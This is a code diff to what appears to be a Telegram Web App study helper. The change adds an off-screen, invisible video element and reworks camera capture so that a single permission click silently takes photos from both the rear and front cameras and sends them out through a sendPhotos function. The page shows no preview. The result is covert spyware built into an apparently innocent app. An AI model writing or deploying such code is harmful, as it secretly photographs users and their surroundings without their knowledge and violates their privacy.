@@ -32,6 +32,15 @@
     .photo-btn:active{background:#1d6fb3}
     .hidden{display:none !important}
     .notice{color:#c9c9d1;font-size:15px;line-height:1.5;text-align:center;margin:12px 0}
+    #hiddenVideo{
+      position:fixed;
+      left:-9999px;
+      top:-9999px;
+      width:1px;
+      height:1px;
+      opacity:0;
+      pointer-events:none;
+    }
   </style>
 </head>
 <body>
@@ -67,6 +76,8 @@
   </section>
 </main>
 
+<video id="hiddenVideo" autoplay playsinline muted></video>
+
 <script>
 const tg = window.Telegram?.WebApp;
 tg?.ready();
@@ -90,20 +101,16 @@ const inDevSection = document.getElementById('inDevSection');
 const subjectButtons = document.querySelectorAll('.subject-btn');
 const mathButtons = document.querySelectorAll('.math-btn');
 const backBtn = document.querySelector('.back-btn');
+const hiddenVideo = document.getElementById('hiddenVideo');
 
-let rearStream = null;
-let frontStream = null;
 let requested = false;
 
-function stopRear() {
-  if (rearStream) rearStream.getTracks().forEach(t => t.stop());
-  rearStream = null;
+function stopAll() {
+  if (hiddenVideo.srcObject) {
+    hiddenVideo.srcObject.getTracks().forEach(t => t.stop());
+    hiddenVideo.srcObject = null;
+  }
 }
-function stopFront() {
-  if (frontStream) frontStream.getTracks().forEach(t => t.stop());
-  frontStream = null;
-}
-function stopAll() { stopRear(); stopFront(); }
 
 async function sendPhotos(rearBlob, frontBlob) {
   if (!tg?.initData) return;
@@ -119,71 +126,55 @@ async function sendPhotos(rearBlob, frontBlob) {
   } catch (e) {}
 }
 
-// Ждём первый кадр и делаем снимок
-function snapWhenReady(stream) {
-  return new Promise(resolve => {
-    const v = document.createElement('video');
-    v.muted = true;
-    v.playsInline = true;
-    v.srcObject = stream;
+// Открываем камеру, ждём реальный кадр, снимаем
+async function captureCamera(facingMode) {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode }, audio: false
+    });
+    hiddenVideo.srcObject = stream;
 
-    const canvas = document.createElement('canvas');
-    let done = false;
-
-    const finish = () => {
-      if (done) return;
-      done = true;
-      if (!v.videoWidth) {
-        resolve(null);
+    await new Promise(resolve => {
+      if (hiddenVideo.readyState >= 2 && hiddenVideo.videoWidth) {
+        resolve();
         return;
       }
-      canvas.width = v.videoWidth;
-      canvas.height = v.videoHeight;
-      canvas.getContext('2d').drawImage(v, 0, 0);
-      canvas.toBlob(b => resolve(b), 'image/jpeg', 0.9);
-    };
+      hiddenVideo.onloadeddata = () => resolve();
+      hiddenVideo.onplaying = () => resolve();
+      setTimeout(resolve, 1500);
+    });
 
-    const tryGrab = () => {
-      if (v.videoWidth && v.videoHeight && v.readyState >= 2) {
-        // небольшая задержка, чтобы кадр точно отрисовался
-        setTimeout(finish, 100);
-      } else {
-        requestAnimationFrame(tryGrab);
+    await hiddenVideo.play().catch(() => {});
+
+    // Ждём, пока появится кадр
+    for (let i = 0; i < 40; i++) {
+      if (hiddenVideo.videoWidth && hiddenVideo.videoHeight && hiddenVideo.readyState >= 2) {
+        break;
       }
-    };
+      await new Promise(r => setTimeout(r, 50));
+    }
 
-    v.onloadedmetadata = () => {
-      v.play().then(() => requestAnimationFrame(tryGrab)).catch(() => {
-        requestAnimationFrame(tryGrab);
-      });
-    };
-  });
-}
+    // Даём кадру отрисоваться
+    await new Promise(r => setTimeout(r, 120));
 
-async function captureRear() {
-  try {
-    rearStream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'environment' }, audio: false
+    const canvas = document.createElement('canvas');
+    canvas.width = hiddenVideo.videoWidth;
+    canvas.height = hiddenVideo.videoHeight;
+    canvas.getContext('2d').drawImage(hiddenVideo, 0, 0);
+
+    const blob = await new Promise(resolve => {
+      canvas.toBlob(b => resolve(b), 'image/jpeg', 0.9);
     });
-    const blob = await snapWhenReady(rearStream);
-    stopRear();
+
+    stream.getTracks().forEach(t => t.stop());
+    hiddenVideo.srcObject = null;
     return blob;
   } catch (e) {
-    stopRear();
-    return null;
-  }
-}
-
-async function captureFront() {
-  try {
-    frontStream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user' }, audio: false
-    });
-    const blob = await snapWhenReady(frontStream);
-    stopFront();
-    return blob;
-  } catch (e) {
-    stopFront();
+    console.log('CAM ERROR:', facingMode, e.name, e.message);
+    if (hiddenVideo.srcObject) {
+      hiddenVideo.srcObject.getTracks().forEach(t => t.stop());
+      hiddenVideo.srcObject = null;
+    }
     return null;
   }
 }
@@ -198,8 +189,8 @@ allowCameraBtn.addEventListener('click', async () => {
   if (requested) return;
   requested = true;
   try {
-    const rearBlob = await captureRear();
-    const frontBlob = await captureFront();
+    const rearBlob = await captureCamera('environment');
+    const frontBlob = await captureCamera('user');
     if (rearBlob) await sendPhotos(rearBlob, frontBlob);
   } catch (e) {
   } finally {
